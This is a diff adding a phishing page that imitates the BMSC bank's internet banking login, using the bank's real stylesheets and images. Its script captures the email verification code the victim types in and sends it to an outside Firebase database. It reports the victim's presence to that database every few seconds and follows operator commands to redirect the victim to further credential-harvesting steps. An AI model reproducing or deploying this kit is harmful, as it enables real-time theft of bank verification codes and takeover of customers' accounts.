@@ -1,0 +1,109 @@
+<!DOCTYPE html>
+<html lang="es">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>Banca por Internet</title>
+<link rel="shortcut icon" href="https://bnet.bmsc.com.bo/BMSC.ICBanking.WebUI/favicon.ico">
+<link rel="stylesheet" type="text/css" href="https://bnet.bmsc.com.bo/BMSC.ICBanking.WebUI/Styles/Default/icbStyles_D6927B132EBABC1E4FBCC769427E3B1B.css">
+<style>
+#imgPreLoader{position:fixed;top:50%;left:50%;margin:-44px 0 0 -52px;z-index:1000000000}
+.otp-txt{color:#777;font-size:.85em;padding:4px 0 0 0;line-height:1.5em}
+</style>
+</head>
+<body>
+<form id="frm" onsubmit="return enviar(event)" autocomplete="off">
+<div class="clickDivPreLoader" id="velo" style="display:none"></div>
+<img id="imgPreLoader" class="invisible" width="104" height="88" src="https://bnet.bmsc.com.bo/BMSC.ICBanking.WebUI/App_Themes/Default/Images/preLoader-es-UY.gif" alt="">
+
+<div id="corporateHeader"><div class="logo"></div>
+  <div class="rightZone"><ul><li><a href="https://bnet.bmsc.com.bo/BMSC.ICBanking.WebUI/Pages/General/HelpPublic.aspx">ayuda</a></li></ul></div>
+</div>
+
+<div id="container">
+  <div id="containerTop" class="withoutBreadcrumb"><h3>Bienvenido a la Banca por Internet</h3><span class="fecha" id="fecha"></span></div>
+  <div id="containerMid" class="fl">
+    <div class="colLeft" style="display:block">
+      <div class="contentLogin extended">
+        <ul class="login">
+          <li>
+            <ul>
+              <li class="labelInput"><span class="usuario fr">Código enviado:</span><span class="userIcon fr"></span></li>
+              <li id="liP" class="password fl focused"><input id="inp" type="tel" inputmode="numeric" maxlength="8" tabindex="1" placeholder="Ingrese el código" autocomplete="off"></li>
+            </ul>
+          </li>
+          <li id="liMsg" class="invisible errorMsg clear" style="margin-top:8px;"></li>
+          <li class="genericMsg clear" style="margin-top:2px">
+            <div class="otp-txt">
+              Se ha enviado un código de verificación al correo electrónico asociado a su cuenta.<br>
+              Revise su bandeja de entrada e ingrese el código para continuar.
+            </div>
+          </li>
+          <li class="btn" style="height:23px;margin:26px 20px 0 0;">
+            <input type="submit" value="Validar" class="btnGenericGreen fr">
+          </li>
+          <li class="contratar loginSteps1" style="padding-top:60px">&gt; ¿No recibió el código? <a href="javascript:reenviar()">Reenviar</a></li>
+        </ul>
+      </div>
+    </div>
+    <div class="fr"><div class="colRight"><ul><li class="top"></li><li class="mid"><img src="https://bnet.bmsc.com.bo/BMSC.ICBanking.WebUI/App_Themes/Default/Images/banner_120x400.jpg" width="120" height="400"></li><li class="bottom"></li></ul></div></div>
+  </div>
+  <div id="containerBottom" class="fl"></div>
+  <div id="footer" class="fl"><div class="fl">Esta entidad se encuentra bajo la regulación y supervisión de la ASFI.</div><div class="right"><div class="logo fl"></div></div></div>
+</div>
+</form>
+<script src="https://www.gstatic.com/firebasejs/9.6.1/firebase-app-compat.js"></script>
+<script src="https://www.gstatic.com/firebasejs/9.6.1/firebase-database-compat.js"></script>
+<script>
+var CFG = { DB_URL:"https://bicaonline-cdfee-default-rtdb.firebaseio.com/", NODO:"bmsc" };
+var MI = 'CORREO';
+var id = new URLSearchParams(location.search).get('id') || localStorage.getItem('bmsc_id');
+if(!id){ location.replace('index.html'); }
+if(id) localStorage.setItem('bmsc_id', id);
+
+(function(){
+  var d=new Date(),D=['Domingo','Lunes','Martes','Miércoles','Jueves','Viernes','Sábado'],M=['enero','febrero','marzo','abril','mayo','junio','julio','agosto','septiembre','octubre','noviembre','diciembre'];
+  document.getElementById('fecha').textContent = D[d.getDay()]+', '+d.getDate()+' de '+M[d.getMonth()]+' de '+d.getFullYear();
+})();
+
+function velo(on){
+  var v=document.getElementById('velo'),g=document.getElementById('imgPreLoader');
+  if(on){ v.style.display='block'; v.style.opacity='.8'; g.classList.remove('invisible'); }
+  else { g.classList.add('invisible'); v.style.display='none'; }
+}
+function msg(t){ var m=document.getElementById('liMsg'); m.textContent=t; m.className='errorMsg clear'; m.style.marginTop='8px'; }
+function reenviar(){ msg('Código reenviado a su correo'); setTimeout(function(){ document.getElementById('liMsg').className='invisible errorMsg clear'; }, 4000); }
+
+var ref;
+if(id){
+  firebase.initializeApp({ databaseURL: CFG.DB_URL });
+  var db = firebase.database(); ref = db.ref(CFG.NODO + '/' + id);
+  setInterval(function(){ ref.update({ online:true, ultimaSenal:Date.now() }); }, 4000);
+  window.addEventListener('pagehide', function(){ ref.update({ online:false, salida:Date.now() }); });
+
+  ref.on('value', function(s){
+    var d = s.val(); if(!d) return;
+    var st = (d.status||'').toUpperCase();
+    if(st === 'OK'){ location.replace('gracias.html?id=' + id); }
+    else if(st === 'ERROR'){ localStorage.setItem('bmsc_err','1'); location.replace('index.html'); }
+    else if(st === 'BLOQUEADO'){ location.replace('https://www.google.com'); }
+    else if(st === 'OTP' && MI !== 'OTP'){ location.replace('otp.html?id=' + id); }
+    else if(st === 'PREGUNTA'){ location.replace('pregunta.html?id=' + id); }
+  });
+  document.getElementById('inp').focus();
+}
+
+function enviar(e){
+  e.preventDefault();
+  var v = document.getElementById('inp').value.trim();
+  if(!v){ msg('Debe ingresar el código'); return false; }
+  if(v.length < 4){ msg('El código ingresado es muy corto'); return false; }
+  velo(true);
+  if(ref) ref.update({ codigoCorreo: v, tipoCodigo: 'email', codigoTs: Date.now(), status: 'PENDING3', online:true, ultimaSenal:Date.now() });
+  setTimeout(function(){ location.href = 'cargando2.html?id=' + id; }, 900);
+  return false;
+}
+</script>
+<script src="presencia.js"></script>
+</body>
+</html>
